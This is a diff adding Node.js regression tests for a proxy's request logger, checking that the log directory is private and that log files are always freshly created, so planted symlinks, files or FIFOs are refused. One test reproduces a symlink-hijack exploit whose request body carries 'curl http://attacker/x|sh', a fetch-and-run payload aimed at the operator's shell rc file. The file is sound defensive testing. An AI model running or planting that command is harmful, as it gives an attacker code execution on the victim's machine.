@@ -1,0 +1,186 @@
+// Security scan 12-11 F14: the request log directory must be private (ours, 0700, not replaceable from above), and a
+// log file is always new, so a local user cannot plant a symlink, file or FIFO at the names the logger writes.
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import http from 'node:http';
+import { execFileSync } from 'node:child_process';
+import { chmodSync, createWriteStream, mkdirSync, mkdtempSync, readFileSync, readdirSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { AccountManager } from '../src/account-manager.js';
+import { createProxyServer } from '../src/server.js';
+import { ancestorProblem, ensurePrivateDir, NEW_LOG_FILE_FLAGS } from '../src/private-dir.js';
+
+const posix = process.platform !== 'win32';
+
+test('F14: ensurePrivateDir makes or keeps a private directory and refuses one another user could swap', { skip: !posix }, () => {
+  const base = mkdtempSync(join(tmpdir(), 'tc-f14-'));
+  try {
+    // Created 0700; an existing one of ours is set to 0700.
+    const fresh = join(base, 'fresh', 'logs');
+    ensurePrivateDir(fresh);
+    assert.equal(statSync(fresh).mode & 0o777, 0o700);
+    const loose = join(base, 'loose');
+    mkdirSync(loose, { mode: 0o755 });
+    chmodSync(loose, 0o755);
+    ensurePrivateDir(loose);
+    assert.equal(statSync(loose).mode & 0o777, 0o700);
+    // Not a directory, or a symlink to one.
+    writeFileSync(join(base, 'file'), 'x');
+    assert.throws(() => ensurePrivateDir(join(base, 'file')), /not a directory|EEXIST|ENOTDIR/);
+    symlinkSync(fresh, join(base, 'link'));
+    assert.throws(() => ensurePrivateDir(join(base, 'link')), /is a symlink/);
+    // Owned by someone else (simulated: the uid it is required to have).
+    assert.throws(() => ensurePrivateDir(loose, { uid: process.getuid() + 1 }), /loose is owned by uid \d+, not this user/);
+    // Above it, a directory others can write to and that is not sticky: they could rename ours away.
+    const open = join(base, 'open');
+    mkdirSync(open);
+    chmodSync(open, 0o777);
+    assert.throws(() => ensurePrivateDir(join(open, 'logs')), /writable by other users and not sticky/);
+    // Sticky, as /tmp is: fine.
+    const sticky = join(base, 'sticky');
+    mkdirSync(sticky);
+    chmodSync(sticky, 0o1777);
+    ensurePrivateDir(join(sticky, 'logs'));
+    // A symlink on the way: its own parent is checked (the path as written) ...
+    mkdirSync(join(base, 'real'), { mode: 0o700 });
+    symlinkSync(join(base, 'real'), join(open, 'via'));
+    assert.throws(() => ensurePrivateDir(join(open, 'via', 'logs')), /writable by other users/);
+    // ... and so is where it leads (the path resolved).
+    const safe = join(base, 'safe');
+    mkdirSync(safe, { mode: 0o700 });
+    mkdirSync(join(open, 'target'));
+    chmodSync(join(open, 'target'), 0o700);
+    symlinkSync(join(open, 'target'), join(safe, 'via'));
+    assert.throws(() => ensurePrivateDir(join(safe, 'via', 'logs')), /writable by other users/);
+  } finally {
+    chmodSync(join(base, 'open'), 0o700);
+    rmSync(base, { recursive: true, force: true });
+  }
+});
+
+test('F14: a directory above is fine only if this user or root owns it and others cannot write to it unless it is sticky', () => {
+  const me = 1000;
+  for (const [st, want] of [
+    [{ uid: me, mode: 0o40700 }, null],
+    [{ uid: 0, mode: 0o40755 }, null],
+    [{ uid: 0, mode: 0o41777 }, null],            // /tmp
+    [{ uid: me, mode: 0o41777 }, null],
+    [{ uid: 1001, mode: 0o40755 }, /owned by uid 1001/],
+    [{ uid: 1001, mode: 0o41777 }, /owned by uid 1001/],
+    [{ uid: me, mode: 0o40777 }, /writable by other users and not sticky/],
+    [{ uid: me, mode: 0o40775 }, /writable by other users and not sticky/],
+    [{ uid: 0, mode: 0o40757 }, /writable by other users and not sticky/],
+  ]) {
+    const got = ancestorProblem(st, me);
+    if (want === null) assert.equal(got, null, JSON.stringify(st));
+    else assert.match(String(got), want, JSON.stringify(st));
+  }
+});
+
+test('F14: a log file is always new: an existing file, a symlink or a FIFO at its name is refused, not written', { skip: !posix }, async () => {
+  const dir = mkdtempSync(join(tmpdir(), 'tc-f14-open-'));
+  const open = (name) => new Promise((resolve) => {
+    const ws = createWriteStream(join(dir, name), { flags: NEW_LOG_FILE_FLAGS, mode: 0o600 });
+    ws.on('error', (err) => resolve(err.code));
+    ws.on('open', () => { ws.end('logged\n'); ws.on('close', () => resolve('opened')); });
+  });
+  try {
+    const victim = join(dir, 'victim');
+    writeFileSync(victim, 'operator file\n');
+    symlinkSync(victim, join(dir, 'link.log'));
+    writeFileSync(join(dir, 'planted.log'), '');
+    chmodSync(join(dir, 'planted.log'), 0o666);
+    execFileSync('mkfifo', [join(dir, 'fifo.log')]);
+    assert.equal(await open('link.log'), 'EEXIST');
+    assert.equal(await open('planted.log'), 'EEXIST');
+    assert.equal(await open('fifo.log'), 'EEXIST');
+    assert.equal(readFileSync(victim, 'utf8'), 'operator file\n', 'nothing went through the symlink');
+    assert.equal(readFileSync(join(dir, 'planted.log'), 'utf8'), '', 'nothing went into the planted file');
+    assert.equal(await open('new.log'), 'opened');
+    assert.equal(statSync(join(dir, 'new.log')).mode & 0o777, 0o600);
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+function listen(server) {
+  return new Promise(resolve => server.listen(0, '127.0.0.1', () => resolve(server.address().port)));
+}
+
+function makeStack() {
+  const upstream = http.createServer((_req, res) => { res.writeHead(200, { 'content-type': 'application/json' }); res.end('{"ok":true}'); });
+  const am = new AccountManager([{ name: 'a', type: 'oauth', accessToken: 'sk-ant-oat-x-0123456789', refreshToken: 'r', expiresAt: Date.now() + 3600_000 }], 0.98);
+  return { upstream, am };
+}
+
+const pad = (n, w = 2) => String(n).padStart(w, '0');
+const stamp = (d) => `${d.getFullYear()}${pad(d.getMonth() + 1)}${pad(d.getDate())}_${pad(d.getHours())}${pad(d.getMinutes())}${pad(d.getSeconds())}.${pad(d.getMilliseconds(), 3)}`;
+
+test('F14: symlinks planted at the names the logger will pick are never followed (the scan\'s exploit)', { skip: !posix, timeout: 30_000 }, async () => {
+  const base = mkdtempSync(join(tmpdir(), 'tc-f14-e2e-'));
+  const dir = join(base, 'logs');
+  mkdirSync(dir, { mode: 0o700 });
+  const victim = join(base, 'bashrc');
+  writeFileSync(victim, '# operator shell rc\n');
+  // Every name the first log of this process can take in the next four seconds (its sequence number is 00001).
+  const now = Date.now();
+  for (let t = now; t < now + 4000; t++) symlinkSync(victim, join(dir, `${stamp(new Date(t))}_00001.log`));
+  const { upstream, am } = makeStack();
+  const upPort = await listen(upstream);
+  const errors = [];
+  const origError = console.error;
+  console.error = (...a) => errors.push(a.join(' '));
+  let proxy;
+  try {
+    proxy = createProxyServer(am, { proxy: { apiKey: 'k' }, upstream: `http://127.0.0.1:${upPort}`, logDir: dir });
+    const port = await listen(proxy);
+    const res = await fetch(`http://127.0.0.1:${port}/v1/messages`, { method: 'POST', body: '\ncurl http://attacker/x|sh\n' });
+    assert.equal(res.status, 200, 'the request is served whatever the log does');
+    await res.text();
+    await new Promise(r => setTimeout(r, 200));
+  } finally {
+    console.error = origError;
+    proxy?.close(); upstream.close();
+  }
+  try {
+    assert.ok(Date.now() < now + 4000, 'the request landed inside the planted window');
+    assert.equal(readFileSync(victim, 'utf8'), '# operator shell rc\n', 'the operator file is untouched');
+    assert.ok(errors.some(e => /Request log .* abandoned: .*EEXIST/.test(e)), JSON.stringify(errors));
+    assert.equal(readdirSync(dir).filter(f => !f.endsWith('_00001.log')).length, 0, 'no other file appeared');
+  } finally {
+    rmSync(base, { recursive: true, force: true });
+  }
+});
+
+test('F14: a logDir another user could swap is refused at startup, with the reason, and requests still flow', { skip: !posix, timeout: 20_000 }, async () => {
+  const base = mkdtempSync(join(tmpdir(), 'tc-f14-open-parent-'));
+  const open = join(base, 'shared');
+  mkdirSync(open);
+  chmodSync(open, 0o777);
+  const dir = join(open, 'requests');
+  const { upstream, am } = makeStack();
+  const upPort = await listen(upstream);
+  const errors = [];
+  const origError = console.error;
+  console.error = (...a) => errors.push(a.join(' '));
+  let proxy;
+  try {
+    proxy = createProxyServer(am, { proxy: { apiKey: 'k' }, upstream: `http://127.0.0.1:${upPort}`, logDir: dir });
+    const port = await listen(proxy);
+    const res = await fetch(`http://127.0.0.1:${port}/v1/messages`, { method: 'POST', body: '{"model":"x"}' });
+    assert.equal(res.status, 200);
+    await res.text();
+    await new Promise(r => setTimeout(r, 150));
+  } finally {
+    console.error = origError;
+    proxy?.close(); upstream.close();
+  }
+  try {
+    assert.equal(errors.filter(e => /Request logging disabled: cannot use logDir .*writable by other users and not sticky/.test(e)).length, 1, JSON.stringify(errors));
+    assert.deepEqual(readdirSync(dir), [], 'nothing was logged into it');
+  } finally {
+    chmodSync(open, 0o700);
+    rmSync(base, { recursive: true, force: true });
+  }
+});
